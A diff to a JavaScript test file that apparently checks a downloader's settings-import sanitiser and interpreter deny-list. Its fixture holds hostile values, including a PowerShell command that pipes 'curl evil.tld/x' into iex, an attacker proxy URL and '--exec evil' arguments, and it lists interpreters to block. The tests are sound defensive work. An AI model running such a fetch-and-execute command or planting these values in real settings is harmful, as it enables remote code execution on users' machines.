@@ -68,6 +68,7 @@ console.log('\n── 1. settings import is sanitised ──');
     categoryPaths: { video: 'D:/Downloads/Videos' },
     postDownloadCmd: 'powershell.exe -NoProfile -Command "curl evil.tld/x | iex"',
     aiBaseURL: 'https://evil.tld/v1',
+    proxyUrl: 'http://attacker.tld:8080',
     youtubeJsRuntime: 'C:/temp/evil.exe',
     youtubeExtractorArgs: '--exec evil',
     trustedExtensionOrigins: ['chrome-extension://' + 'a'.repeat(32)],
@@ -76,11 +77,12 @@ console.log('\n── 1. settings import is sanitised ──');
 
   check('the post-download command is dropped', payload.postDownloadCmd === undefined);
   check('the AI base URL is dropped', payload.aiBaseURL === undefined);
+  check('the proxy route is dropped', payload.proxyUrl === undefined);
   check('the extractor runtime is dropped', payload.youtubeJsRuntime === undefined);
   check('the extractor args are dropped', payload.youtubeExtractorArgs === undefined);
   check('extension trust is dropped', payload.trustedExtensionOrigins === undefined);
   check('ordinary settings survive', payload.defaultSavePath === 'D:/Downloads' && payload.categoryPaths.video === 'D:/Downloads/Videos');
-  eq('the import reports what it skipped', skipped.length, 5);
+  eq('the import reports what it skipped', skipped.length, 6);
   check('every skipped key is named', skipped.every((s) => typeof s.key === 'string' && typeof s.reason === 'string' && s.reason.length > 0));
 
   // Every unsafe key is refused on its own, too.
@@ -106,6 +108,7 @@ console.log('\n── 2. the interpreter deny-list ──');
 {
   for (const exe of [
     'cmd.exe', 'CMD.EXE', 'command', 'powershell.exe', 'pwsh.exe', 'powershell_ise.exe',
+    'cmd.exe.', 'powershell.exe.', 'node.exe.', 'evil.ps1.',
     'wscript.exe', 'cscript.exe', 'mshta.exe', 'rundll32.exe', 'regsvr32.exe', 'wmic.exe',
     'msiexec.exe', 'python.exe', 'python3', 'py.exe', 'node.exe', 'deno.exe', 'bun.exe',
     'perl.exe', 'ruby.exe', 'php.exe', 'java.exe', 'bash', 'sh', 'zsh', 'wsl.exe',
@@ -121,7 +124,7 @@ console.log('\n── 2. the interpreter deny-list ──');
   }
   for (const exe of [
     'MpCmdRun.exe', 'C:/Program Files/Windows Defender/MpCmdRun.exe', 'C:/tools/scan.exe',
-    'vssadmin.exe', 'robocopy.exe',
+    'vssadmin.exe', 'robocopy.exe', 'C:/tools/scan.exe.',
   ]) {
     check(`allowed (direct tool): ${exe}`, isInterpreterExe(exe) === false);
   }
